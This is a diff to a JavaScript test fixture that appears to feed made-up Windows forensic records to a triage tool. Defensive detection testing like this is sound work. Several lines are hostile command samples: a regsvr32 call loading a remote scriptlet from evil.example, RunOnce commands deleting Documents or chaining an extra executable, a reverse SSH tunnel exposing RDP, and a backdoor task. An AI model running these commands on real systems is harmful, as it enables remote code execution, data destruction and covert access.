@@ -17,16 +17,55 @@ const starts = [home + "Local\\Discord\\beacon.exe", home + "Local\\Discord\\Upd
 const od = "C:\\Users\\sam\\AppData\\Local\\Microsoft\\OneDrive\\", cmd = "C:\\Windows\\system32\\cmd.exe", tidy = [`rmdir /s /q "${od}18.025.0204.0009"`, `rmdir /s /q "${od}18.025.0204.0009\\amd64"`, `del /q "${od}Update\\OneDriveSetup.exe"`,
   `rmdir /s /q "${od}18.025.0204.0009" & C:\\x.exe`, `rmdir /s /q "${od}..\\..\\Documents"`, `rmdir /s /q "C:\\Users\\sam\\Documents"`, `start "${od}18.025.0204.0009"`];
 const machine = [{ label: "Computer name", value: "PC-7", from: "SYSTEM" }, { label: "Windows installed", value: "2026-03-07 08:30:00", from: "SOFTWARE" }];
-global.TRAWL_READ.registry = { read: () => ({ what: "made up", records: 1, machine, events: [...tidy.map((c, i) => ({ t: T + 20 + i, kind: "autostart", what: "Set to start once", who: "sam", path: cmd, command: `${cmd} /q /c ${c}`, detail: "Once " + i, from: "NTUSER.DAT" })), ...starts.map((p, i) => ({ t: T + i, kind: "autostart", what: "Starts at sign-in", who: "sam", path: p, command: `"${p}" --hidden`, detail: "Run key " + i, from: "NTUSER.DAT" }))] }) };
+const loadPoints = [
+  { t: T + 60, kind: "load-point", what: "Run once for each account as it signs in", who: "", path: "regsvr32.exe", command: "regsvr32.exe /s /n /i:U shell32.dll", detail: "Active Setup, {89820200-ECBD-11cf-8B85-00AA005B4340}", from: "SOFTWARE, Wow6432Node\\Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath" },
+  { t: T + 61, kind: "load-point", what: "Run once for each account as it signs in", who: "", path: "regsvr32.exe", command: "regsvr32.exe /s /n /i:U shell32.dll", detail: "Active Setup, {89820200-ECBD-11cf-8B85-00AA005B4340}", from: "SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath" },
+  // Lookalikes (each given a distinct path or what? Same path/what groups into one finding, so test hostile command in separate group + mixed group below!)
+  { t: T + 62, kind: "load-point", what: "Run once for each account as it signs in", who: "", path: "C:\\Windows\\System32\\scrobj.exe", command: "regsvr32.exe /s /n /i:http://evil.example/a.sct scrobj.dll", detail: "Active Setup, {89820200-ECBD-11cf-8B85-00AA005B4340}", from: "SOFTWARE, Wow6432Node\\Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath" },
+  { t: T + 63, kind: "load-point", what: "Run once for each account as it signs in", who: "", path: "C:\\Windows\\SysWOW64\\regsvr32.exe", command: "regsvr32.exe /s /n /i:U shell32.dll", detail: "Active Setup, {11111111-2222-3333-4444-555555555555}", from: "SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{11111111-2222-3333-4444-555555555555}, StubPath" },
+  { t: T + 64, kind: "load-point", what: "Run once for each account as it signs in", who: "", path: "evil.dll", command: "regsvr32.exe /s /n /i:U evil.dll", detail: "Active Setup, {89820200-ECBD-11cf-8B85-00AA005B4340}", from: "SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath" },
+];
+global.TRAWL_READ.registry = { read: () => ({ what: "made up", records: 1, machine, portable: ["Authorized USB", "F:\\"], events: [...loadPoints, ...tidy.map((c, i) => ({ t: T + 20 + i, kind: "autostart", what: "Set to start once", who: "sam", path: cmd, command: `${cmd} /q /c ${c}`, detail: "Once " + i, from: "NTUSER.DAT" })), ...starts.map((p, i) => ({ t: T + i, kind: "autostart", what: "Starts at sign-in", who: "sam", path: p, command: `"${p}" --hidden`, detail: "Run key " + i, from: "NTUSER.DAT" }))] }) };
 const senders = [["C:\\Users\\Public\\teams.exe", 4e9, 1], ["C:\\Program Files\\Zoom\\bin\\zoom.exe", 4e9, 1], ["C:\\Program Files\\Zoom\\bin\\slack.exe", 60e9, 1], ["C:\\ProgramData\\sync.exe", 4e9, 200]];
 global.TRAWL_READ.srum = { read: () => ({ what: "made up", records: 1, events: senders.flatMap(([p, sent, hours]) => Array.from({ length: hours }, (_, i) => ({ t: T + i * 3600, kind: "network-use", what: "Sent", who: "sam", path: p, sent: sent / hours, received: 1000, detail: "", from: "SRUDB.dat" }))) }) };
 const sites = ["https://evil.blob.core.windows.net/a.exe", "https://storage.googleapis.com/b.exe", "https://download.microsoft.com/c.exe",
   "http://store-images.s-microsoft.com/image/a", "http://storage.googleapis.com/update-delta/" + "abcdefghijklmnop".repeat(2) + "/2/1/x.crxd", "http://storage.googleapis.com/update-delta-x/a.exe", "https://msftspeechmodelsprod.azureedge.net/SR/a.bin", "https://msftspeechmodels.azureedge.net/SR/a.bin"];
 // Who made an account, and when: Windows' setup under its first name, somebody working as Windows now, and setup's name on another day.
 const made = [["setup", "WORKGROUP\\WIN-1A2B3C4D5E6$", 0], ["first", "MINWINPC$", 1], ["now", "WORKGROUP\\PC-7$", 2], ["person", "PC-7\\sam", 3], ["later", "WORKGROUP\\WIN-1A2B3C4D5E6$", 40 * 86400], ["like it", "WORKGROUP\\WIN-1A2B3C4D5E6", 4]];
-global.TRAWL_READ.logs = global.TRAWL_READ.evtx = { read: () => ({ what: "made up", records: 1, events: [
+const opened = [
+  ["E:\\RM#1\\proposal.docx", "Drive label Authorized USB, serial 5C75-4D3E"],
+  ["F:\\Secret\\by_letter.docx", "Drive label Other, serial 7777-8888"],
+  ["D:\\de\\archive.zip", "On a CD or DVD (label EXAMPLE CD, serial E297-F1A5)"],
+  ["E:\\Secret\\plan.docx", "On a removable drive (label USB, serial 1111-2222)"],
+  ["D:\\Docs\\internal.docx", "Drive label Data, serial 1234-5678"],
+  ["C:\\Users\\sam\\notes.docx", "Drive label Authorized USB, serial CA0C-7A48"],
+  ["D:\\Data\\local.docx", "Drive serial 9999-8888"],
+];
+const realLinks = global.TRAWL_READ.links;
+global.TRAWL_READ.links = { read: (b, w) => (w && w.name === "test.lnk" ? { what: "made up", records: 1, events: opened.map(([p, d], i) => ({ t: T + 80 + i, kind: "opened", what: "Opened", who: "sam", path: p, detail: d, from: "test.lnk" })) } : realLinks.read(b, w)) };
+global.TRAWL_READ.logs = global.TRAWL_READ.evtx = { read: () => ({ what: "made up", records: 1,
+  accounts: [{ sid: "S-1-5-21-1-2-3-1000", name: "defaultuser0", t: T + 200 }, { sid: "S-1-5-21-1-2-3-1300", name: "newacct", t: T + 300 }],
+  events: [
   ...sites.map((s, i) => ({ t: T + i, kind: "download", what: "Background transfer", who: "sam", path: "", host: s, detail: s, from: "Bits.evtx, event 59" })),
   ...made.map(([n, who, i]) => ({ t: T + i, kind: "account", what: "Account created", who, path: "", detail: `PC-7\\${n}, S-1-5-21-1-2-3-1001`, from: "Security.evtx, event 4720" })),
+  // ANONYMOUS LOGON within minutes of krbtgt vs an hour later, plus non-ANONYMOUS actor near krbtgt.
+  { t: T + 100, kind: "account", what: "Account created", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "EXAMPLE\\krbtgt, S-1-5-21-9-8-7-502", from: "Security.evtx, event 4720" },
+  { t: T + 105, kind: "group", what: "Added to a group", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "CN=krbtgt,CN=Users,DC=example,DC=test added to EXAMPLE\\Denied RODC", from: "Security.evtx, event 4728" },
+  { t: T + 110, kind: "account", what: "Account created", who: "EXAMPLE\\bob", path: "", detail: "EXAMPLE\\sneaky, S-1-5-21-9-8-7-1201", from: "Security.evtx, event 4720" },
+  { t: T + 3700, kind: "account", what: "Account created", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "EXAMPLE\\late_anon, S-1-5-21-9-8-7-1202", from: "Security.evtx, event 4720" },
+  // defaultuser0 removal on install day vs 5 days later, plus enabled/admin and lookalike defaultuser01.
+  { t: T + 200, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0, S-1-5-21-1-2-3-1000", from: "Security.evtx, event 4726" },
+  { t: T + 200, kind: "group", what: "Removed from a group", who: "PC-7\\Admin", path: "", detail: "S-1-5-21-1-2-3-1000 removed from Builtin\\Users", from: "Security.evtx, event 4733" },
+  { t: T + 200, kind: "group", what: "Removed from a group", who: "PC-7\\Admin", path: "", detail: "S-1-5-21-1-2-3-1000 removed from PC-7\\None", from: "Security.evtx, event 4729" },
+  { t: T + 205, kind: "group", what: "Added to a group", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0 added to Builtin\\Administrators", from: "Security.evtx, event 4732" },
+  { t: T + 206, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser01, S-1-5-21-1-2-3-1099", from: "Security.evtx, event 4726" },
+  { t: T + 5 * 86400, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0, S-1-5-21-1-2-3-1002", from: "Security.evtx, event 4726" },
+  // Folding None and Users into Account created (keeping Administrators separate), vs standalone Users addition.
+  { t: T + 300, kind: "account", what: "Account created", who: "PC-7\\sam", path: "", detail: "PC-7\\newacct, S-1-5-21-1-2-3-1300", from: "Security.evtx, event 4720" },
+  { t: T + 301, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to PC-7\\None", from: "Security.evtx, event 4728" },
+  { t: T + 301, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to Builtin\\Users", from: "Security.evtx, event 4732" },
+  { t: T + 302, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to Builtin\\Administrators", from: "Security.evtx, event 4732" },
+  { t: T + 400, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "PC-7\\existingacct added to Builtin\\Users", from: "Security.evtx, event 4732" },
   ...["a", "b", "c"].map((n, i) => ({ t: T + 50 + i, kind: "service-installed", what: "Service installed", who: "", path: `C:\\Windows\\System32\\${n}svc.exe`, detail: `Name ${n}`, from: "System.evtx, event 7045" }))] }) };
 const task = (exec, args = "") => `<?xml version="1.0"?>\n<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><RegistrationInfo><Date>2026-03-07T09:00:00</Date></RegistrationInfo><Actions><Exec><Command>${exec}</Command><Arguments>${args}</Arguments></Exec></Actions></Task>`;
 const tasks = { root: ["C:\\backdoor.exe"], intel: ["C:\\Intel\\svc.exe", "-connect 203.0.113.9"], ssh: ["C:\\Windows\\System32\\OpenSSH\\ssh.exe", "-N -R 4444:127.0.0.1:3389 u@203.0.113.9"], build: ["C:\\Program Files\\Build\\MSBuild.exe", "C:\\Windows\\debug\\x.xml"],
@@ -37,6 +76,7 @@ const still = [["Rank", "Kind", "Name", "Runs", "Where", "Account", "SetUpUtc", 
   ...Array.from({ length: 120 }, (_, i) => ["look", "Service", "n" + i, "C:\\x.exe", "HKLM", "", "", "", "", "Made up", ""]), ...Array.from({ length: 7 }, (_, i) => ["ordinary", "Service", "o" + i, "C:\\x.exe", "HKLM", "", "", "", "", "", ""])];
 const files = Object.entries({
   "C/Users/sam/NTUSER.DAT": "x", "C/Windows/System32/sru/SRUDB.dat": "x", "C/Windows/System32/winevt/Logs/System.evtx": "x",
+  "C/Users/sam/AppData/Roaming/Microsoft/Windows/Recent/test.lnk": "x",
   ...Object.fromEntries(Object.entries(tasks).map(([n, a]) => ["C/Windows/System32/Tasks/" + n, task(...a)])),
   "collection.json": JSON.stringify({ tool: "trawl-collect", version: "made up", looked: [{ id: "iis-logs", found: "many", copied: 0, bytes: 0 }] }),
   "Live/persistence.csv": still.map((r) => r.map(cell).join(",")).join("\r\n"),
